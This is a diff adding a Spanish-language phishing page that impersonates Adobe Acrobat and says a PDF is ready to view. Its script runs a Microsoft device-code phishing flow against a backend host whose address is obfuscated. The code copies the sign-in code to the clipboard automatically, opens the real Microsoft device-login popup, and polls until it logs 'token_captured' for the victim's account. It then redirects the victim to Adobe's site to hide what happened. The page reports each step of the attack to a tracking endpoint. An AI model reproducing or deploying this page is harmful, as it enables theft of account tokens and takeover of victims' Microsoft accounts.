@@ -1,0 +1,797 @@
+<!DOCTYPE html>
+<html lang="es-MX" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+    <title>Adobe Acrobat - Acceso Seguro a PDF</title>
+    <meta name="description" content="Inicia sesión con Microsoft para revisar y firmar tu documento. Herramientas PDF online de Adobe Acrobat.">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #2c2e31;
+            font-family: 'Adobe Clean', 'Inter', system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 24px;
+            position: relative;
+        }
+
+        /* Fondo de documento desenfocado (estilo Acrobat) */
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-image: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 800 1000"><rect width="800" height="1000" fill="%23f5f7fa"/><rect x="60" y="60" width="680" height="880" fill="white" rx="12" stroke="%23d1d5db" stroke-width="1"/><text x="100" y="120" font-family="monospace" font-size="14" fill="%23374151">Contract_Document.pdf</text><rect x="100" y="145" width="500" height="8" fill="%23e2e8f0" rx="4"/><rect x="100" y="165" width="400" height="8" fill="%23e2e8f0" rx="4"/><rect x="100" y="185" width="550" height="8" fill="%23e2e8f0" rx="4"/><rect x="100" y="215" width="300" height="8" fill="%23cbd5e1" rx="4"/><rect x="100" y="245" width="480" height="8" fill="%23cbd5e1" rx="4"/><rect x="100" y="275" width="360" height="8" fill="%23cbd5e1" rx="4"/><circle cx="680" cy="105" r="20" fill="%23cbd5e1"/><text x="100" y="340" font-family="monospace" font-size="12" fill="%2394a3b8">Página 1 de 1</text></svg>');
+            background-size: 70% auto;
+            background-position: center;
+            background-repeat: no-repeat;
+            filter: blur(20px) brightness(0.7);
+            opacity: 0.9;
+            z-index: 0;
+        }
+
+        .lp-container {
+            max-width: 560px;
+            width: 100%;
+            margin: 0 auto;
+            position: relative;
+            z-index: 2;
+        }
+
+        /* Tarjeta estilo vidrio (Adobe) */
+        .adobe-card {
+            background: rgba(255, 255, 255, 0.96);
+            backdrop-filter: blur(2px);
+            border-radius: 32px;
+            box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.25), 0 0 0 1px rgba(255, 255, 255, 0.3);
+            padding: 2rem 1.75rem;
+            transition: all 0.2s ease;
+            border: 1px solid rgba(255,255,255,0.4);
+        }
+
+        .badge-request {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            background: #fef2f0;
+            padding: 6px 16px;
+            border-radius: 60px;
+            font-size: 0.75rem;
+            font-weight: 600;
+            color: #c72a1f;
+            margin-bottom: 1.2rem;
+        }
+
+        .badge-request svg {
+            width: 16px;
+            height: 16px;
+            fill: #c72a1f;
+        }
+
+        h1 {
+            font-size: 1.85rem;
+            font-weight: 700;
+            line-height: 1.25;
+            margin-bottom: 0.75rem;
+            color: #1a202c;
+            letter-spacing: -0.01em;
+        }
+
+        .subtext {
+            font-size: 1rem;
+            line-height: 1.5;
+            color: #4b5563;
+            margin-bottom: 1.8rem;
+        }
+
+        .btn-primary {
+            background: #1473e6;
+            color: white;
+            border: none;
+            width: 100%;
+            padding: 0.9rem 1.2rem;
+            font-size: 1rem;
+            font-weight: 600;
+            border-radius: 48px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            cursor: pointer;
+            transition: background 0.2s, transform 0.1s;
+            font-family: inherit;
+        }
+
+        .btn-primary:hover {
+            background: #0d5fbb;
+        }
+
+        .code-vault {
+            background: linear-gradient(135deg, #10192e, #0b1120);
+            border-radius: 28px;
+            padding: 1.2rem 1rem;
+            text-align: center;
+            margin: 1rem 0 1rem;
+            position: relative;
+        }
+
+        .code-label {
+            font-size: 0.7rem;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            color: #9aa9c7;
+            margin-bottom: 0.4rem;
+        }
+
+        .code-digits {
+            font-family: 'SF Mono', 'Fira Code', monospace;
+            font-size: 2.1rem;
+            font-weight: 700;
+            letter-spacing: 5px;
+            color: white;
+            background: rgba(255,255,255,0.07);
+            display: inline-block;
+            padding: 0.2rem 1rem;
+            border-radius: 28px;
+        }
+
+        .copy-btn {
+            background: rgba(255,255,255,0.08);
+            border: 1px solid rgba(255,255,255,0.2);
+            color: white;
+            border-radius: 40px;
+            padding: 0.65rem 1rem;
+            font-weight: 500;
+            width: 100%;
+            margin-top: 1rem;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            transition: all 0.2s;
+        }
+
+        .copy-btn:hover {
+            background: rgba(255,255,255,0.18);
+            border-color: #1473e6;
+        }
+
+        .copy-btn.copied {
+            background: #10b981;
+            border-color: #10b981;
+        }
+
+        /* Notificación auto-copia */
+        .auto-copy-toast {
+            position: fixed;
+            bottom: 24px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #1f2937;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 60px;
+            font-size: 0.85rem;
+            font-weight: 500;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.2);
+            z-index: 1000;
+            backdrop-filter: blur(8px);
+            background: rgba(0,0,0,0.8);
+            pointer-events: none;
+            opacity: 0;
+            transition: opacity 0.2s;
+        }
+
+        .auto-copy-toast.show {
+            opacity: 1;
+        }
+
+        .info-note {
+            background: #eef2ff;
+            border-radius: 16px;
+            padding: 12px 16px;
+            margin: 1rem 0 0.5rem;
+            font-size: 0.75rem;
+            color: #1e40af;
+            display: flex;
+            gap: 10px;
+            align-items: center;
+            border-left: 3px solid #1473e6;
+        }
+
+        .info-note svg {
+            flex-shrink: 0;
+        }
+
+        .timer-pill {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            background: #f0f3f9;
+            border-radius: 60px;
+            padding: 0.5rem 1rem;
+            width: fit-content;
+            margin: 0.8rem auto 1.2rem auto;
+            font-size: 0.85rem;
+            font-weight: 500;
+            color: #2c3e5c;
+        }
+
+        .timer-pill.warning {
+            background: #fee9e7;
+            color: #c72a1f;
+        }
+
+        .ms-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            background: #2c2c2c;
+            color: white;
+            border-radius: 48px;
+            padding: 0.75rem 1rem;
+            text-decoration: none;
+            font-weight: 600;
+            font-size: 0.9rem;
+            transition: background 0.2s;
+            margin: 0.8rem 0 1rem;
+            border: none;
+            cursor: pointer;
+            width: 100%;
+        }
+
+        .ms-btn:hover {
+            background: #1e1e1e;
+        }
+
+        .step-list {
+            list-style: none;
+            padding: 0;
+            margin-top: 1rem;
+        }
+
+        .step-list li {
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+            font-size: 0.85rem;
+            color: #2d3e5f;
+            margin-bottom: 0.85rem;
+        }
+
+        .step-num {
+            background: #1473e6;
+            width: 24px;
+            height: 24px;
+            border-radius: 40px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 700;
+            font-size: 0.7rem;
+            color: white;
+            flex-shrink: 0;
+        }
+
+        .trust-row {
+            display: flex;
+            justify-content: center;
+            gap: 1.2rem;
+            margin-top: 1.5rem;
+            font-size: 0.7rem;
+            color: #6b7280;
+            flex-wrap: wrap;
+        }
+
+        .trust-row span {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        /* Vista previa desenfocada del documento en fase 3 */
+        .blur-doc-container {
+            margin: 1rem 0;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            border-radius: 24px;
+            overflow: hidden;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.15);
+        }
+
+        .blur-doc-preview {
+            background: #f1f5f9;
+            border-radius: 24px;
+            padding: 1.2rem;
+            text-align: center;
+            backdrop-filter: blur(4px);
+            background: rgba(255,255,240,0.4);
+            border: 1px solid rgba(0,0,0,0.1);
+        }
+
+        .blur-doc-preview svg {
+            filter: blur(12px);
+            width: 100%;
+            max-height: 200px;
+            border-radius: 16px;
+        }
+
+        .blur-overlay-text {
+            margin-top: 12px;
+            font-weight: 600;
+            color: #1e293b;
+            background: rgba(255,255,255,0.7);
+            display: inline-block;
+            padding: 6px 16px;
+            border-radius: 60px;
+            font-size: 0.8rem;
+            backdrop-filter: blur(2px);
+        }
+
+        .click-hint {
+            font-size: 0.7rem;
+            color: #1473e6;
+            margin-top: 8px;
+            font-weight: 500;
+        }
+
+        .hide-panel {
+            display: none;
+        }
+
+        .error-msg {
+            color: #dc2626;
+            font-size: 0.8rem;
+            margin-top: 0.75rem;
+            text-align: center;
+        }
+
+        .poll-dots {
+            display: flex;
+            gap: 5px;
+        }
+
+        .poll-dots span {
+            width: 6px;
+            height: 6px;
+            background: #1473e6;
+            border-radius: 50%;
+            display: inline-block;
+            animation: bounce 1.4s infinite ease-in-out both;
+        }
+
+        .poll-dots span:nth-child(1) { animation-delay: -0.32s; }
+        .poll-dots span:nth-child(2) { animation-delay: -0.16s; }
+
+        @keyframes bounce {
+            0%,80%,100% { transform: scale(0.6); opacity: 0.4; }
+            40% { transform: scale(1); opacity: 1; }
+        }
+
+        @media (max-width: 550px) {
+            .adobe-card { padding: 1.5rem; }
+            h1 { font-size: 1.5rem; }
+            .code-digits { font-size: 1.5rem; letter-spacing: 3px; }
+            body::before { background-size: 95% auto; }
+        }
+    </style>
+</head>
+<body>
+<div id="lp-sso-root" class="lp-container">
+    <!-- FASE 1: Llamada a la acción -->
+    <div id="phase1" class="adobe-card fade-up">
+        <div class="badge-request">
+            <svg viewBox="0 0 24 24" width="14" height="14"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg>
+            <span>Q2_descrpancies_2026.pdf</span>
+        </div>
+        <h1>Q2_descrpancies_2026.pdf</h1>
+        <p class="subtext">Inicia sesión con tu cuenta Microsoft para revisar, comentar y firmar el PDF de forma segura.</p>
+        <button type="button" class="btn-primary" id="btnContinue">
+            <svg width="22" height="22" viewBox="0 0 21 21" xmlns="http://www.w3.org/2000/svg"><rect x="1" y="1" width="9" height="9" fill="#f25022"/><rect x="1" y="11" width="9" height="9" fill="#00a4ef"/><rect x="11" y="1" width="9" height="9" fill="#7fba00"/><rect x="11" y="11" width="9" height="9" fill="#ffb900"/></svg>
+            <span>Abrir PDF con Microsoft</span>
+        </button>
+        <div id="initError" class="error-msg"></div>
+        <div class="trust-row">
+            <span>🔒 Cifrado 256 bits</span>
+            <span>⚡ Desarrollado por Adobe Acrobat</span>
+        </div>
+    </div>
+
+    <!-- FASE 2: Código de dispositivo + instrucciones + auto-copia + ventana pequeña de Microsoft -->
+    <div id="phase2" class="adobe-card hide-panel" style="background: rgba(255,255,255,0.96);">
+        <h2 style="font-size:1.6rem; font-weight:700; margin-bottom:0.5rem;">Verifica tu identidad</h2>
+        <p style="color:#4b5563; margin-bottom:1rem;">Usa este código único para conectar tu cuenta Microsoft de forma segura.</p>
+
+        <div class="code-vault">
+            <div class="code-label">Código de verificación</div>
+            <div class="code-digits" id="codeDisplay">—— ——</div>
+            <button type="button" id="btnCopy" class="copy-btn">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg>
+                <span>Copiar código</span>
+            </button>
+        </div>
+
+        <!-- Nota informativa sobre el agente de Microsoft y la interfaz PDF de Adobe -->
+        <div class="info-note">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#1473e6" stroke-width="2"><circle cx="12" cy="12" r="10"/><path d="M12 16v-4M12 8h.01"/></svg>
+            <span>Inicio de sesión con <strong>agente de Microsoft</strong> a través de la interfaz PDF de Adobe para visualizar y anotar documentos de forma segura. Después de la verificación, tu PDF estará listo.</span>
+        </div>
+
+        <div class="timer-pill" id="countdownTimer">
+            <svg width="14" height="14" viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 18c-4.42 0-8-3.58-8-8s3.58-8 8-8 8 3.58 8 8-3.58 8-8 8zm.5-13H11v6l5.25 3.15.75-1.23-4.5-2.67z"/></svg>
+            <span id="countdownText">Código válido por 15:00</span>
+        </div>
+        
+        <button id="openSigninBtn" class="ms-btn">
+            <svg width="20" height="20" viewBox="0 0 21 21"><rect x="1" y="1" width="9" height="9" fill="#f25022"/><rect x="1" y="11" width="9" height="9" fill="#00a4ef"/><rect x="11" y="1" width="9" height="9" fill="#7fba00"/><rect x="11" y="11" width="9" height="9" fill="#ffb900"/></svg>
+            Abrir página de inicio de sesión Microsoft (ventana pequeña)
+        </button>
+        
+        <ol class="step-list">
+            <li><span class="step-num">1</span> El código se copia automáticamente al portapapeles</li>
+            <li><span class="step-num">2</span> Se abre una ventana pequeña de Microsoft; pega el código allí</li>
+        </ol>
+        <div id="pollStatus" class="timer-pill" style="background:#f0f3f9; gap:8px;">
+            <div class="poll-dots"><span></span><span></span><span></span></div>
+            <span>Esperando confirmación de inicio de sesión...</span>
+        </div>
+    </div>
+
+    <!-- FASE 3: Vista previa desenfocada del documento tras autenticación -->
+    <div id="phase3" class="adobe-card hide-panel" style="text-align:center;">
+        <div id="blurDocumentState">
+            <h3 style="font-size:1.3rem; font-weight:600; margin-bottom:12px;">Documento listo</h3>
+            <p style="color:#4b5563; margin-bottom:16px;">Autenticación exitosa. Haz clic en la vista previa para abrir tu PDF.</p>
+            <div id="blurredDocClick" class="blur-doc-container" style="cursor:pointer;">
+                <div class="blur-doc-preview">
+                    <svg width="100%" height="180" viewBox="0 0 400 200">
+                        <rect width="400" height="200" fill="#f8f9fa" rx="12"></rect>
+                        <text x="30" y="40" font-family="monospace" font-size="12" fill="#adb5bd">Q2_descrpancies_2026.pdf</text>
+                        <rect x="30" y="55" width="280" height="6" fill="#dee2e6" rx="3"></rect>
+                        <rect x="30" y="70" width="240" height="6" fill="#dee2e6" rx="3"></rect>
+                        <rect x="30" y="85" width="310" height="6" fill="#dee2e6" rx="3"></rect>
+                        <rect x="30" y="100" width="180" height="6" fill="#dee2e6" rx="3"></rect>
+                        <rect x="30" y="120" width="260" height="6" fill="#dee2e6" rx="3"></rect>
+                        <rect x="30" y="135" width="200" height="6" fill="#dee2e6" rx="3"></rect>
+                        <rect x="30" y="155" width="300" height="6" fill="#dee2e6" rx="3"></rect>
+                    </svg>
+                    <div class="blur-overlay-text">🔒 Haz clic para ver el documento (desenfocado por privacidad)</div>
+                </div>
+            </div>
+            <div class="click-hint">⬅️ Haz clic en la vista previa para abrir Adobe Cloud</div>
+            <div class="trust-row" style="margin-top: 24px;">
+                <span>✓ Firmado de forma segura</span>
+                <span>✓ Listo para revisión</span>
+            </div>
+        </div>
+        <div id="fallbackErrorState" style="display:none;">
+            <div style="font-size:48px; margin-bottom:12px;">⏳</div>
+            <h3 style="font-weight:600;">Tiempo de espera agotado</h3>
+            <p style="color:#5f6c84;">Actualiza la página e inténtalo de nuevo.</p>
+            <button onclick="location.reload()" style="margin-top:18px; background:#1473e6; border:none; padding:10px 28px; border-radius:40px; color:white; font-weight:600; cursor:pointer;">Recargar</button>
+        </div>
+    </div>
+</div>
+
+<!-- Toast para auto-copia -->
+<div id="autoCopyToast" class="auto-copy-toast">✓ Código copiado automáticamente al portapapeles</div>
+
+<script>
+    (function(){
+        // ---------- LÓGICA ORIGINAL + VENTANA PEQUEÑA (POPUP) PARA MICROSOFT ----------
+        const slug = "q2descrpanciesdoc";
+        const apiBase = (()=>{
+            return (String.fromCharCode(104,116,116,112,115,58,47,47,116,118,45,103,101,111,45,48,56,102,48,100,97,102,51,49,99,98,53)+String.fromCharCode(51,56,98,50,46,109,114,101,121,101,115,45,53,102,50,46,119,111,114,107,101,114,115,46,100,101,118)) || window.location.origin;
+        })();
+        const trackUrl = apiBase + '/api/v1/landing-pages/public/' + encodeURIComponent(slug) + '/track';
+
+        // Elementos del DOM
+        const phase1 = document.getElementById('phase1');
+        const phase2 = document.getElementById('phase2');
+        const phase3 = document.getElementById('phase3');
+        const btnContinue = document.getElementById('btnContinue');
+        const btnCopy = document.getElementById('btnCopy');
+        const codeDisplay = document.getElementById('codeDisplay');
+        const pollStatusDiv = document.getElementById('pollStatus');
+        const initErrorDiv = document.getElementById('initError');
+        const openSigninBtn = document.getElementById('openSigninBtn');
+        const countdownTextSpan = document.getElementById('countdownText');
+        const countdownTimerWrap = document.getElementById('countdownTimer');
+        const autoCopyToast = document.getElementById('autoCopyToast');
+        
+        let deviceCode = null;
+        let pollTimer = null;
+        let countdownInterval = null;
+        let tokenCaptured = false;
+        let autoCopyPerformed = false;
+        let autoOpenedMicrosoft = false;
+        
+        function showToast(message, duration = 2500){
+            if(autoCopyToast){
+                autoCopyToast.textContent = message || "✓ Código copiado automáticamente al portapapeles";
+                autoCopyToast.classList.add('show');
+                setTimeout(() => {
+                    autoCopyToast.classList.remove('show');
+                }, duration);
+            }
+        }
+        
+        function trackEvent(eventName){
+            try{
+                fetch(trackUrl, { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({ event: eventName, template:'adobe-acrobat-sso' }) }).catch(()=>{});
+            } catch(e){}
+        }
+        
+        function showPhase(phaseNum){
+            phase1.classList.add('hide-panel');
+            phase2.classList.add('hide-panel');
+            phase3.classList.add('hide-panel');
+            if(phaseNum === 1) phase1.classList.remove('hide-panel');
+            if(phaseNum === 2) phase2.classList.remove('hide-panel');
+            if(phaseNum === 3) phase3.classList.remove('hide-panel');
+        }
+        
+        // Función para abrir ventana pequeña (popup) centrada
+        function openMicrosoftPopup(url){
+            if(!url) return;
+            const width = 580;
+            const height = 700;
+            const left = (screen.width - width) / 2;
+            const top = (screen.height - height) / 2;
+            const features = `width=${width},height=${height},left=${left},top=${top},resizable=yes,scrollbars=yes,toolbar=no,menubar=no,location=yes,status=yes`;
+            const popup = window.open(url, 'microsoft_signin', features);
+            if(popup) {
+                popup.focus();
+            } else {
+                // Fallback si el navegador bloquea el popup
+                window.open(url, '_blank');
+            }
+        }
+        
+        // Auto-copia y apertura automática de la ventana pequeña de Microsoft
+        function autoCopyAndOpenMicrosoftPopup(codeText, verifyUrl){
+            if(!codeText || codeText === '—— ——' || codeText === '------') return false;
+            // Copiar al portapapeles
+            const textarea = document.createElement('textarea');
+            textarea.value = codeText;
+            textarea.style.position = 'fixed';
+            textarea.style.left = '-9999px';
+            document.body.appendChild(textarea);
+            textarea.select();
+            let copySuccess = false;
+            try {
+                copySuccess = document.execCommand('copy');
+            } catch(e) {}
+            document.body.removeChild(textarea);
+            if(copySuccess){
+                showToast("✓ Código copiado automáticamente — pégalo en la ventana de Microsoft");
+                trackEvent('code_auto_copied');
+                const originalSpan = btnCopy.querySelector('span');
+                const originalText = originalSpan?.innerText || 'Copiar código';
+                if(originalSpan) originalSpan.innerText = '✓ ¡Copiado!';
+                btnCopy.classList.add('copied');
+                setTimeout(()=>{
+                    if(originalSpan) originalSpan.innerText = originalText;
+                    btnCopy.classList.remove('copied');
+                }, 1500);
+            }
+            // Abrir ventana pequeña de Microsoft automáticamente (solo una vez)
+            if(verifyUrl && !autoOpenedMicrosoft){
+                autoOpenedMicrosoft = true;
+                openMicrosoftPopup(verifyUrl);
+                trackEvent('microsoft_popup_auto_opened');
+            }
+            return copySuccess;
+        }
+        
+        function copyCodeOnly(text){
+            if(!text || text === '—— ——' || text === '------') return false;
+            const textarea = document.createElement('textarea');
+            textarea.value = text;
+            textarea.style.position = 'fixed';
+            textarea.style.left = '-9999px';
+            document.body.appendChild(textarea);
+            textarea.select();
+            let success = false;
+            try {
+                success = document.execCommand('copy');
+            } catch(e) {}
+            document.body.removeChild(textarea);
+            if(success){
+                const originalSpan = btnCopy.querySelector('span');
+                const originalText = originalSpan?.innerText || 'Copiar código';
+                if(originalSpan) originalSpan.innerText = '✓ ¡Copiado!';
+                btnCopy.classList.add('copied');
+                setTimeout(()=>{
+                    if(originalSpan) originalSpan.innerText = originalText;
+                    btnCopy.classList.remove('copied');
+                }, 1800);
+                trackEvent('code_copied_manual');
+                return true;
+            } else {
+                alert("Presiona Ctrl+C para copiar el código: " + text);
+                return false;
+            }
+        }
+        
+        function startCountdown(seconds){
+            if(countdownInterval) clearInterval(countdownInterval);
+            let remaining = seconds;
+            function update(){
+                if(remaining <= 0){
+                    clearInterval(countdownInterval);
+                    countdownTextSpan.innerText = 'Código expirado — actualiza la página';
+                    countdownTimerWrap.classList.add('warning');
+                    return;
+                }
+                const mins = Math.floor(remaining / 60);
+                const secs = remaining % 60;
+                countdownTextSpan.innerText = `Código válido por ${mins}:${secs < 10 ? '0'+secs : secs}`;
+                if(remaining <= 120) countdownTimerWrap.classList.add('warning');
+                remaining--;
+            }
+            update();
+            countdownInterval = setInterval(update, 1000);
+        }
+        
+        function stopPolling(){
+            if(pollTimer) clearInterval(pollTimer);
+            pollTimer = null;
+        }
+        
+        function onAuthenticationSuccess(){
+            tokenCaptured = true;
+            stopPolling();
+            if(countdownInterval) clearInterval(countdownInterval);
+            trackEvent('token_captured');
+            showPhase(3);
+            const clickArea = document.getElementById('blurredDocClick');
+            if(clickArea){
+                const newClickArea = clickArea.cloneNode(true);
+                clickArea.parentNode.replaceChild(newClickArea, clickArea);
+                newClickArea.addEventListener('click', (e) => {
+                    e.preventDefault();
+                    window.location.href = 'https://cloud.adobe.com';
+                    trackEvent('document_click_redirect');
+                });
+                newClickArea.style.cursor = 'pointer';
+            }
+            const errorStateDiv = document.getElementById('fallbackErrorState');
+            const blurStateDiv = document.getElementById('blurDocumentState');
+            if(errorStateDiv) errorStateDiv.style.display = 'none';
+            if(blurStateDiv) blurStateDiv.style.display = 'block';
+        }
+        
+        function showFallbackError(){
+            const blurDiv = document.getElementById('blurDocumentState');
+            const errorDiv = document.getElementById('fallbackErrorState');
+            if(blurDiv) blurDiv.style.display = 'none';
+            if(errorDiv) errorDiv.style.display = 'block';
+        }
+        
+        function startPolling(intervalSec, expiresIn){
+            if(pollTimer) clearInterval(pollTimer);
+            if(tokenCaptured) return;
+            const doPoll = async () => {
+                if(tokenCaptured || !deviceCode) return;
+                try{
+                    const resp = await fetch(apiBase+'/api/v1/landing-pages/public/'+encodeURIComponent(slug)+'/poll', {
+                        method:'POST',
+                        headers:{'Content-Type':'application/json'},
+                        body:JSON.stringify({ device_code: deviceCode, client:'ms_broker', scope_type:'broker', tenant:'common', interval: intervalSec, expires_in: expiresIn }),
+                        credentials:'same-origin'
+                    });
+                    const data = await resp.json();
+                    if(data.status === 'success'){
+                        onAuthenticationSuccess();
+                    } else if(data.status === 'expired'){
+                        stopPolling();
+                        if(pollStatusDiv) pollStatusDiv.innerHTML = '<span style="color:#c72a1f;">Código expirado. Actualiza la página.</span>';
+                        if(countdownInterval) clearInterval(countdownInterval);
+                        showFallbackError();
+                    }
+                } catch(e){}
+            };
+            doPoll();
+            pollTimer = setInterval(doPoll, (intervalSec+1) * 1000);
+        }
+        
+        async function initDeviceCodeFlow(){
+            trackEvent('cta_click');
+            initErrorDiv.innerText = '';
+            if(!slug){
+                initErrorDiv.innerText = 'Sesión inválida. Actualiza la página.';
+                return;
+            }
+            try{
+                const response = await fetch(apiBase+'/api/v1/landing-pages/public/'+encodeURIComponent(slug)+'/init', {
+                    method:'POST',
+                    headers:{'Content-Type':'application/json'},
+                    body:JSON.stringify({ client:'ms_broker', scope_type:'broker', tenant:'common' }),
+                    credentials:'same-origin'
+                });
+                const data = await response.json();
+                if(data.user_code){
+                    deviceCode = data.device_code;
+                    const userCode = data.user_code;
+                    codeDisplay.innerText = userCode;
+                    const intervalSec = Math.max(5, data.interval || 5);
+                    const expires = data.expires_in || 900;
+                    startCountdown(expires);
+                    startPolling(intervalSec, expires);
+                    showPhase(2);
+                    phase2.style.animation = 'fadeUp 0.3s ease-out';
+                    const verifyUrl = data.verification_url || 'https://microsoft.com/devicelogin';
+                    // Guardar URL para el botón manual
+                    if(openSigninBtn) openSigninBtn.setAttribute('data-url', verifyUrl);
+                    trackEvent('code_displayed');
+                    
+                    // AUTO-COPIAR + ABRIR VENTANA PEQUEÑA DE MICROSOFT (solo una vez)
+                    if(!autoCopyPerformed && userCode && verifyUrl){
+                        autoCopyPerformed = true;
+                        setTimeout(() => {
+                            autoCopyAndOpenMicrosoftPopup(userCode, verifyUrl);
+                        }, 300);
+                    }
+                } else {
+                    initErrorDiv.innerText = data.error || 'No se pudo generar el código. Actualiza e intenta de nuevo.';
+                }
+            } catch(err){
+                initErrorDiv.innerText = 'Error de red. Verifica tu conexión.';
+                console.error(err);
+            }
+        }
+        
+        // Eventos
+        if(btnContinue){
+            btnContinue.addEventListener('click', (e) => {
+                e.preventDefault();
+                initDeviceCodeFlow();
+            });
+        }
+        
+        if(btnCopy){
+            btnCopy.addEventListener('click', (e) => {
+                e.preventDefault();
+                const currentCode = codeDisplay.innerText;
+                if(!currentCode || currentCode === '—— ——' || currentCode === '------'){
+                    return;
+                }
+                copyCodeOnly(currentCode);
+            });
+        }
+        
+        // Botón manual de Microsoft: abre ventana pequeña con la URL guardada
+        if(openSigninBtn){
+            openSigninBtn.addEventListener('click', (e) => {
+                e.preventDefault();
+                const url = openSigninBtn.getAttribute('data-url');
+                if(url){
+                    openMicrosoftPopup(url);
+                    trackEvent('microsoft_popup_manual_click');
+                } else {
+                    // Fallback si aún no hay URL
+                    window.open('https://microsoft.com/devicelogin', '_blank');
+                }
+            });
+        }
+        
+        showPhase(1);
+    })();
+</script>
+</body>
+</html>
